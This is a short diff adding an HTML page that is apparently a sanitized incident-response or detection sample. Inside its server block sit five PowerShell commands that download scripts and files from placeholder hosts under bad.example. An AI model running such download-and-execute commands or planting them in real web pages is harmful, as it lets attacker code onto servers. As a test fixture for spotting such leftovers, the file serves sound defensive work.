@@ -1,0 +1,11 @@
+<!DOCTYPE html>
+<html><body>
+<%
+' Sanitized ASPX IR: PowerShell download leftovers embedded in page dumps
+' (New-Object Net.WebClient).DownloadString("https://asp-ps-dl.bad.example/a.ps1")
+Invoke-WebRequest -Uri "https://asp-iwr.bad.example/b.ps1" -OutFile x.ps1
+Invoke-RestMethod -Uri 'https://asp-irm.bad.example/c.json'
+Start-BitsTransfer -Source "https://asp-bits.bad.example/d.bin" -Destination d.bin
+IWR -Uri "https://asp-iwr-alias.bad.example/e"
+%>
+</body></html>
